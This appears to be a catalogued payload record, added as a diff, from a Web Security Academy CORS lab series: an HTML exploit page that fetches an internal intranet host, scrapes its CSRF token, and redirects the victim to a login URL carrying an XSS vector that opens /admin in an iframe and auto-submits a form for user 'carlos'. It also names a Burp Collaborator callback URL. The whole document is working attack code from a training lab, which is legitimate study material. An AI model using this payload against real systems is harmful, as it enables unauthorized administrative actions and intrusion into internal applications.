@@ -1,0 +1,42 @@
+id: wsa/cors/lab-04/cors-lab-04-step-4.html
+title: cors-lab-04-step-4.html
+category: Payloads
+tool: null
+vuln_class: Cors
+tags:
+- wsa
+- cors
+- html
+source_repo: Web-Security-Academy-Series
+source_path: cors/lab-04/cors-lab-04-step-4.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/cors/lab-04/cors-lab-04-step-4.html
+source_license: GPL-3.0-or-later
+upstream_hash: 776335a05e2303227250d2685ac31ee0e3530e8ea13902cd74a3400be68106c4
+ingest_hash: 48fb9a03f6db6e0cdf8d8a4168a2954f11f723f6f17429561f33490663257d39
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # cors-lab-04-step-4.html
+
+  ```html
+  <html>
+      <script>
+          collaboratorURL = 'http://d4i329wl1e1wjgh7cec94oo51w7mvb.burpcollaborator.net'
+          url = 'http://192.168.0.181:8080'
+
+          fetch(url)
+          .then(response => response.text())
+          .then(text =>{
+              try {
+                  xss_vector = '"><iframe src=/admin onload="var f=this.contentWindow.document.forms[0]; if(f.username)f.username.value=\'carlos\',f.submit()">';
+                  login_path = '/login?username='+encodeURIComponent(xss_vector)+'&password=random&csrf='+text.match(/csrf" value="([^"]+)"/);
+                  location = url + login_path;
+
+              } catch(err){
+
+              }
+          });
+      </script>
+  </html>
+  ```
